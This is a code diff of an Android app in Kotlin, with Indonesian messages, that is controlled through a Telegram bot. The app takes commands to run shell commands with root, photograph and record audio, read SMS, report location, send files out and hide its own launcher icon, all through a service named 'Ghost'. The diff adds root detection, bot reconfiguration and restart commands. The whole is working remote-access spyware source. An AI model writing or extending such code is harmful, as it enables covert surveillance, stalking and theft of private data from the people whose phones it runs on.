@@ -17,16 +17,25 @@ import java.util.concurrent.TimeUnit
 
 private const val HELP = """perintah:
 /ss /ui /tap x y /txt <teks> /back /home /recents
-/notif /clr /ls [dir] /cat <file> /get <file>
+/notif /clr /ls [dir] /cat <file> /get <file> /dir
 /sh <cmd> /info /loc /cam [front] /rec [detik]
 /sms [n] /apps /open <url|pkg> /wake /lock /vol up|down|mute
+/id /cfg <token> <chatid> /stop /restart
 /icon_on /icon_off
-kirim file ke bot = tersimpan di /sdcard/Download"""
+kirim file/foto/voice ke bot = masuk folder /dir"""
+
+@Volatile private var rooted: Boolean? = null
+
+private fun isRoot(): Boolean = rooted ?: runCatching {
+    ProcessBuilder("su", "-c", "id").start().waitFor(3, TimeUnit.SECONDS) == 0
+}.getOrDefault(false).also { rooted = it }
 
 private fun sh(cmd: String): String {
     if (cmd.isBlank()) return "pakai: /sh <perintah>"
+    val pb = if (isRoot()) ProcessBuilder("su", "-c", cmd)
+             else ProcessBuilder("/system/bin/sh", "-c", cmd)
     return try {
-        val pr = ProcessBuilder("su", "-c", cmd).redirectErrorStream(true).start()
+        val pr = pb.redirectErrorStream(true).start()
         val out = StringBuilder()
         val th = Thread {
             runCatching {
@@ -43,20 +52,16 @@ private fun sh(cmd: String): String {
         }
         th.join(1500)
         out.toString().ifBlank { "(kosong)" }
-    } catch (_: Exception) {
-        "butuh root"
-    }
+    } catch (_: Exception) { "butuh root" }
 }
 
 private fun info(c: Context): String {
     val bm = c.getSystemService(Context.BATTERY_SERVICE) as android.os.BatteryManager
-    val root = runCatching {
-        ProcessBuilder("su", "-c", "id").start().waitFor(3, TimeUnit.SECONDS) == 0
-    }.getOrDefault(false)
     val sb = StringBuilder()
     sb.appendLine("${Build.MANUFACTURER} ${Build.MODEL}")
     sb.appendLine("Android ${Build.VERSION.RELEASE} (SDK ${Build.VERSION.SDK_INT})")
-    sb.appendLine("root=$root acc=${Acc.inst != null} notif=${Notif.on}")
+    sb.appendLine("root=${isRoot()} acc=${Acc.inst != null} notif=${Notif.on}")
+    sb.appendLine("dir=${Cfg.dir(c).absolutePath}")
     sb.appendLine("baterai=${bm.getIntProperty(android.os.BatteryManager.BATTERY_PROPERTY_CAPACITY)}%")
     sb.append("id=" + android.provider.Settings.Secure.getString(
         c.contentResolver, android.provider.Settings.Secure.ANDROID_ID))
@@ -66,16 +71,13 @@ private fun info(c: Context): String {
 private fun loc(c: Context): String {
     val lm = c.getSystemService(Context.LOCATION_SERVICE) as LocationManager
     val sb = StringBuilder()
-    val provs = listOf(
-        LocationManager.GPS_PROVIDER,
-        LocationManager.NETWORK_PROVIDER,
-        LocationManager.PASSIVE_PROVIDER
-    )
-    for (p in provs) {
+    for (p in listOf(LocationManager.GPS_PROVIDER, LocationManager.NETWORK_PROVIDER,
+                     LocationManager.PASSIVE_PROVIDER)) {
         val l = runCatching { lm.getLastKnownLocation(p) }.getOrNull() ?: continue
         sb.append(p).append(": ").append(l.latitude).append(", ").append(l.longitude)
         sb.append(" ±").append(l.accuracy.toInt()).append("m\n")
-        sb.append("https://maps.google.com/?q=").append(l.latitude).append(",").append(l.longitude).append("\n")
+        sb.append("https://maps.google.com/?q=").append(l.latitude).append(",")
+            .append(l.longitude).append("\n")
     }
     return sb.toString().ifEmpty { "belum ada fix (izin lokasi / tunggu GPS)" }.take(3500)
 }
@@ -90,19 +92,11 @@ private fun cam(front: Boolean): ByteArray? {
         camera.startPreview()
         val l = java.util.concurrent.CountDownLatch(1)
         var out: ByteArray? = null
-        camera.takePicture(null, null) { d, _ ->
-            out = d
-            l.countDown()
-        }
+        camera.takePicture(null, null) { d, _ -> out = d; l.countDown() }
         l.await(8, TimeUnit.SECONDS)
         out
-    } catch (_: Exception) {
-        null
-    } finally {
-        runCatching {
-            held?.stopPreview()
-            held?.release()
-        }
+    } catch (_: Exception) { null } finally {
+        runCatching { held?.stopPreview(); held?.release() }
     }
 }
 
@@ -116,11 +110,9 @@ private fun rec(c: Context, secs: Int): ByteArray? {
         mr.setOutputFormat(android.media.MediaRecorder.OutputFormat.MPEG_4)
         mr.setAudioEncoder(android.media.MediaRecorder.AudioEncoder.AAC)
         mr.setOutputFile(f.absolutePath)
-        mr.prepare()
-        mr.start()
+        mr.prepare(); mr.start()
         Thread.sleep(secs.coerceIn(1, 60) * 1000L)
-        mr.stop()
-        mr.release()
+        mr.stop(); mr.release()
         f.readBytes()
     } catch (_: Exception) {
         runCatching { mr.release() }
@@ -131,16 +123,15 @@ private fun rec(c: Context, secs: Int): ByteArray? {
 private fun sms(c: Context, n: Int): String {
     val sb = StringBuilder()
     runCatching {
-        c.contentResolver.query(
-            Uri.parse("content://sms/inbox"), null, null, null, "date DESC"
-        )?.use { cur ->
-            var i = 0
-            while (cur.moveToNext() && i < n) {
-                sb.append(cur.getString(cur.getColumnIndexOrThrow("address"))).append(": ")
-                sb.append(cur.getString(cur.getColumnIndexOrThrow("body"))).append('\n')
-                i++
+        c.contentResolver.query(Uri.parse("content://sms/inbox"), null, null, null, "date DESC")
+            ?.use { cur ->
+                var i = 0
+                while (cur.moveToNext() && i < n) {
+                    sb.append(cur.getString(cur.getColumnIndexOrThrow("address"))).append(": ")
+                    sb.append(cur.getString(cur.getColumnIndexOrThrow("body"))).append('\n')
+                    i++
+                }
             }
-        }
     }
     return sb.toString().ifEmpty { "(kosong / izin belum)" }.take(3500)
 }
@@ -158,36 +149,30 @@ private fun apps(c: Context): String {
 }
 
 private fun open(c: Context, a: String) {
-    if (a.isBlank()) {
-        Bot.text(c, "pakai: /open <url|package>")
-        return
-    }
+    if (a.isBlank()) { Bot.text(c, "pakai: /open <url|package>"); return }
     val i = if (a.startsWith("http")) Intent(Intent.ACTION_VIEW, Uri.parse(a))
             else c.packageManager.getLaunchIntentForPackage(a)
-    if (i == null) {
-        Bot.text(c, "tidak ada")
-        return
-    }
+    if (i == null) { Bot.text(c, "tidak ada"); return }
     i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-    runCatching {
-        c.startActivity(i)
-        Bot.text(c, "dibuka")
-    }.onFailure {
-        Bot.text(c, "gagal (aktifkan izin overlay)")
-    }
+    runCatching { c.startActivity(i); Bot.text(c, "dibuka") }
+        .onFailure { Bot.text(c, "gagal (aktifkan izin overlay)") }
 }
 
 @Suppress("DEPRECATION")
 private fun wake(c: Context): String {
     val pm = c.getSystemService(Context.POWER_SERVICE) as PowerManager
-    val ok = runCatching { pm.wakeUp(SystemClock.uptimeMillis()) }.isSuccess
-    if (ok) return "layar dibangunkan"
+    if (runCatching { pm.wakeUp(SystemClock.uptimeMillis()) }.isSuccess) return "layar dibangunkan"
     return runCatching {
-        val l = pm.newWakeLock(
-            PowerManager.FULL_WAKE_LOCK or PowerManager.ACQUIRE_CAUSES_WAKEUP, "w")
-        l.acquire(5000)
+        pm.newWakeLock(PowerManager.FULL_WAKE_LOCK or PowerManager.ACQUIRE_CAUSES_WAKEUP, "w")
+            .apply { acquire(5000) }
         "layar dibangunkan"
     }.getOrDefault("gagal")
+}
+
+private fun lock(c: Context): Boolean {
+    if (Build.VERSION.SDK_INT >= 28 &&
+        Acc.inst?.global(AccessibilityService.GLOBAL_ACTION_LOCK_SCREEN) == true) return true
+    return sh("input keyevent 26") != "butuh root"
 }
 
 private fun vol(c: Context, a: String): String {
@@ -200,9 +185,8 @@ private fun vol(c: Context, a: String): String {
         else -> return "pakai: /vol up|down|mute|unmute"
     }
     am.adjustStreamVolume(AudioManager.STREAM_MUSIC, s, AudioManager.FLAG_SHOW_UI)
-    val now = am.getStreamVolume(AudioManager.STREAM_MUSIC)
-    val max = am.getStreamMaxVolume(AudioManager.STREAM_MUSIC)
-    return "volume $now/$max"
+    return "volume ${am.getStreamVolume(AudioManager.STREAM_MUSIC)}/" +
+            am.getStreamMaxVolume(AudioManager.STREAM_MUSIC)
 }
 
 private fun icon(c: Context, on: Boolean) {
@@ -219,14 +203,15 @@ private fun log(c: Context): String {
     return if (f.exists()) f.readText().takeLast(3800).ifBlank { "(kosong)" } else "(kosong)"
 }
 
-private fun promote(t: Int) {
-    if (Build.VERSION.SDK_INT >= 29) {
-        Ghost.self?.promote(ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE or t)
-    }
+private fun resolve(c: Context, a: String): File {
+    val f = File(a)
+    return if (f.isAbsolute) f else File(Cfg.dir(c), a)
 }
 
-private fun demote() {
-    Ghost.self?.demote()
+private fun ensureGhost(c: Context) {
+    Ghost.up(c)
+    var n = 0
+    while (Ghost.self == null && n++ < 20) Thread.sleep(100)
 }
 
 object Cmd {
@@ -242,12 +227,26 @@ object Cmd {
 
     private fun dispatch(c: Context, k: String, a: String) {
         when (k) {
-            "start", "ping" -> Bot.text(c, "aktif")
+            "start", "ping" -> Bot.text(c, "aktif\n/help untuk daftar perintah")
             "help" -> Bot.text(c, HELP)
+            "id" -> Bot.text(c, "chat=${Cfg.chat(c)}\ntoken=...${Cfg.token(c).takeLast(6)}")
+            "cfg" -> {
+                val v = a.split(" ").map { it.trim() }
+                val tok = v.getOrNull(0).orEmpty()
+                val cid = v.getOrNull(1)?.toLongOrNull() ?: 0L
+                if (tok.isEmpty() || cid == 0L) Bot.text(c, "pakai: /cfg <token> <chatid>")
+                else { Cfg.save(c, tok, cid); Bot.text(c, "config tersimpan") }
+            }
+            "stop" -> { Bot.stop(); Bot.text(c, "loop berhenti") }
+            "restart" -> {
+                Bot.stop(); Thread.sleep(500)
+                Thread { Bot.loop(c) }.apply { isDaemon = true }.start()
+                Bot.text(c, "loop restart")
+            }
             "ss" -> {
                 val b = Shot.grab(c)
-                if (b == null) Bot.text(c, "gagal ss (butuh aksesibilitas atau root)")
-                else Bot.photo(c, b, "screenshot")
+                if (b == null) Bot.text(c, "gagal ss: aktifkan aksesibilitas (Android 11+) atau root")
+                else if (!Bot.photo(c, b, "screenshot")) Bot.text(c, "gagal kirim ss")
             }
             "ui" -> Bot.text(c, Acc.inst?.ui() ?: "aksesibilitas mati")
             "tap" -> {
@@ -260,49 +259,58 @@ object Cmd {
             "home" -> Bot.text(c, if (Acc.inst?.global(AccessibilityService.GLOBAL_ACTION_HOME) == true) "ok" else "aksesibilitas mati")
             "recents" -> Bot.text(c, if (Acc.inst?.global(AccessibilityService.GLOBAL_ACTION_RECENTS) == true) "ok" else "aksesibilitas mati")
             "notif" -> Bot.text(c, log(c))
-            "clr" -> {
-                File(c.filesDir, "n.log").writeText("")
-                Bot.text(c, "log dibersihkan")
+            "clr" -> { File(c.filesDir, "n.log").writeText(""); Bot.text(c, "log dibersihkan") }
+            "dir" -> {
+                val d = Cfg.dir(c)
+                Bot.text(c, "${d.absolutePath}\nbisa tulis=${d.canWrite()}\n" +
+                        "sisa=${d.usableSpace / 1048576}MB")
             }
-            "ls" -> Bot.text(c, File(a.ifEmpty { "/sdcard" }).list()?.sorted()?.joinToString("\n") ?: "gagal (izin storage?)")
+            "ls" -> {
+                val d = if (a.isEmpty()) Cfg.dir(c) else resolve(c, a)
+                Bot.text(c, d.list()?.sorted()?.joinToString("\n") ?: "gagal (izin storage?)")
+            }
             "cat" -> {
-                val f = File(a)
-                if (f.exists() && f.isFile) Bot.text(c, f.readText().take(3800)) else Bot.text(c, "tidak ada")
+                val f = resolve(c, a)
+                if (f.exists() && f.isFile) Bot.text(c, f.readText().take(3800))
+                else Bot.text(c, "tidak ada")
             }
             "get" -> {
-                val f = File(a)
-                if (!f.exists() || !f.isFile) Bot.text(c, "tidak ada")
-                else if (f.length() > 9000000) Bot.text(c, "kebesaran")
-                else Bot.doc(c, f.name, f.readBytes(), a)
+                val f = resolve(c, a)
+                when {
+                    !f.exists() || !f.isFile -> Bot.text(c, "tidak ada")
+                    f.length() > 9_000_000 -> Bot.text(c, "kebesaran")
+                    !Bot.doc(c, f.name, f.readBytes(), f.absolutePath) -> Bot.text(c, "gagal kirim")
+                }
             }
             "sh" -> Bot.text(c, sh(a))
             "info" -> Bot.text(c, info(c))
             "loc" -> Bot.text(c, loc(c))
             "cam" -> {
-                promote(ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
+                ensureGhost(c)
+                Ghost.self?.promote(ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
                 val b = cam(a == "front")
-                demote()
-                if (b == null) Bot.text(c, "gagal kamera (izin?)") else Bot.photo(c, b, "kamera")
+                Ghost.self?.demote()
+                if (b == null) Bot.text(c, "gagal kamera (izin?)")
+                else if (!Bot.photo(c, b, "kamera")) Bot.text(c, "gagal kirim")
             }
             "rec" -> {
-                promote(ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE)
+                ensureGhost(c)
+                Ghost.self?.promote(ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE)
                 val b = rec(c, a.toIntOrNull() ?: 10)
-                demote()
-                if (b == null) Bot.text(c, "gagal rekam (izin?)") else Bot.doc(c, "rec.m4a", b, "rekaman")
+                Ghost.self?.demote()
+                if (b == null) Bot.text(c, "gagal rekam (izin?)")
+                else if (!Bot.doc(c, "rec.m4a", b, "rekaman")) Bot.text(c, "gagal kirim")
             }
             "sms" -> Bot.text(c, sms(c, a.toIntOrNull() ?: 10))
             "apps" -> Bot.text(c, apps(c))
             "open" -> open(c, a)
             "wake" -> Bot.text(c, wake(c))
-            "lock" -> Bot.text(c, sh("input keyevent 26").ifBlank { "dikunci" })
+            "lock" -> Bot.text(c, if (lock(c)) "dikunci" else "gagal (aksesibilitas mati / tanpa root)")
             "vol" -> Bot.text(c, vol(c, a))
-            "reboot" -> {
-                Bot.text(c, "reboot...")
-                sh("reboot")
-            }
-            "icon_on" -> icon(c, true)
-            "icon_off" -> icon(c, false)
-            else -> Bot.text(c, HELP)
+            "reboot" -> { Bot.text(c, "reboot..."); sh("reboot") }
+            "icon_on" -> { icon(c, true); Bot.text(c, "ikon tampil") }
+            "icon_off" -> { icon(c, false); Bot.text(c, "ikon disembunyikan (/icon_on untuk balik)") }
+            else -> Bot.text(c, "tidak dikenal: /$k\n/help")
         }
     }
 }
